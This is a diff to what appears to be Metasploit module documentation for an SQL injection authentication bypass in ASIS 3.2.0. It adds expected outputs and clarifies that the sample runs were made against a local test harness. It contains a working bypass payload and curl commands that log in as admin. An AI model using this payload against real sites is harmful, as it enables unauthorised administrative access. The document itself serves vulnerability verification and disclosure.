@@ -13,6 +13,10 @@ The vulnerability was assigned **CVE-2024-45622** (CVSS 3.1: 9.8) and is documen
 - <https://github.com/advisories/GHSA-8hxv-6g4p-2w59>
 - <https://packetstormsecurity.com/files/181355/ASIS-3.2.0-SQL-Injection.html>
 
+**Fixed version:** as of December 2026 the vendor has not published an official fixed
+release; NVD lists ASIS **3.0.0 through 3.2.0** as affected. Site owners should apply the
+vendor's patched build or parameterise the login query themselves.
+
 A minimal ASIS 3.2.0-compatible login flow for testing (vulnerable, patched and decoy
 variants) is available in the [atoz-nuclei-templates repository](https://github.com/atoz-chevara/atoz-nuclei-templates/blob/main/scripts/lab_asis.py):
 
@@ -67,13 +71,23 @@ harness variants listed under Results and evidence.
 ## Verification Steps
 
 1. Start `msfconsole`.
+   - Expected: the `msf6 >` prompt appears.
 2. `use auxiliary/gather/asis_ci3_sqli_auth_bypass`
+   - Expected: the module banner and a prompt `msf6 auxiliary(gather/asis_ci3_sqli_auth_bypass) >`.
 3. `set RHOSTS <target>`
+   - Expected: `RHOSTS => <target>`.
 4. `set RPORT 80` (or the port serving ASIS; enable `SSL` for HTTPS)
+   - Expected: `RPORT => 80` (or the chosen port).
 5. `set TARGETURI /` (base path if ASIS is installed in a subdirectory)
+   - Expected: `TARGETURI => /` (or the base path).
 6. `run`
+   - Expected on a vulnerable ASIS 3.2.0: the automatic check prints
+     `The service is running, but could not be validated. ASIS login page detected`, then
+     `[+] Authentication bypass successful, the administrator dashboard is accessible as 'admin'`.
+   - Expected on a patched target: `[-] Auxiliary aborted due to failure: not-vulnerable: The login request was rejected with HTTP 200`.
+   - Expected on a non-ASIS web server: `[-] Auxiliary aborted due to failure: not-vulnerable: The target is not exploitable. The target does not appear to be running ASIS`.
 
-Against a vulnerable ASIS 3.2.0:
+Output against the vulnerable **harness** (`lab_asis.py`, 127.0.0.1:8099) — not a live ASIS build:
 
 ```
 msf6 auxiliary(gather/asis_ci3_sqli_auth_bypass) > run
@@ -98,14 +112,21 @@ The bypass is also recorded as a vulnerability in the framework database
 
 ## Scenarios
 
-### ASIS 3.2.0 (vulnerable)
+The console output below was captured against the local HTTP harness (`lab_asis.py`);
+it models the ASIS login flow but does not execute SQL. Live ASIS output has the same
+shape but is not reproduced here. A real patched ASIS build was not tested for this PR —
+"patched" below is the harness's patched variant (login query parameterised).
+
+### Harness — vulnerable variant (127.0.0.1:8099)
 
 ```
 msf6 > use auxiliary/gather/asis_ci3_sqli_auth_bypass
-msf6 auxiliary(gather/asis_ci3_sqli_auth_bypass) > set RHOSTS 192.0.2.10
-RHOSTS => 192.0.2.10
+msf6 auxiliary(gather/asis_ci3_sqli_auth_bypass) > set RHOSTS 127.0.0.1
+RHOSTS => 127.0.0.1
+msf6 auxiliary(gather/asis_ci3_sqli_auth_bypass) > set RPORT 8099
+RPORT => 8099
 msf6 auxiliary(gather/asis_ci3_sqli_auth_bypass) > run
-[*] Running module against 192.0.2.10
+[*] Running module against 127.0.0.1
 [*] Running automatic check ("set AutoCheck false" to disable)
 [!] The service is running, but could not be validated. ASIS login page detected
 [*] Attempting an authentication bypass as 'admin' using username "admin'#"
@@ -116,26 +137,37 @@ msf6 auxiliary(gather/asis_ci3_sqli_auth_bypass) > run
 Confirming with curl before or after the module:
 
 ```bash
-curl -i -s -c cookies.txt -X POST "http://192.0.2.10/asispanel/login/cek" \
+curl -i -s -c cookies.txt -X POST "http://127.0.0.1:8099/asispanel/login/cek" \
   --data-urlencode "username=admin'#" \
   --data-urlencode "password=wrong" \
   --data "submit=LOGIN"
 # HTTP/1.1 303 See Other
 # Location: /asispanel/home
-curl -s -b cookies.txt "http://192.0.2.10/asispanel/home" | grep -i "dashboard"
+curl -s -b cookies.txt "http://127.0.0.1:8099/asispanel/home" | grep -i "dashboard"
 ```
 
-### ASIS 3.2.0 with the login query parameterised (patched)
+### Harness — patched variant (127.0.0.1:8100)
 
 ```
+msf6 auxiliary(gather/asis_ci3_sqli_auth_bypass) > set RHOSTS 127.0.0.1
+RHOSTS => 127.0.0.1
+msf6 auxiliary(gather/asis_ci3_sqli_auth_bypass) > set RPORT 8100
+RPORT => 8100
 msf6 auxiliary(gather/asis_ci3_sqli_auth_bypass) > run
-[*] Running module against 192.0.2.11
+[*] Running module against 127.0.0.1
 [*] Running automatic check ("set AutoCheck false" to disable)
 [!] The service is running, but could not be validated. ASIS login page detected
 [*] Attempting an authentication bypass as 'admin' using username "admin'#"
 [-] Auxiliary aborted due to failure: not-vulnerable: The login request was rejected with HTTP 200
 [*] Auxiliary module execution completed
 ```
+
+### Harness — decoy variant (127.0.0.1:8101)
+
+The decoy harness accepts the login and returns a page with a "Logout" string but no
+dashboard markers. The module does not report success (it returns
+`[-] Auxiliary aborted due to failure: not-vulnerable: ...`), which is the false-positive
+guard described under Confirmation.
 
 ### Non-ASIS host
 
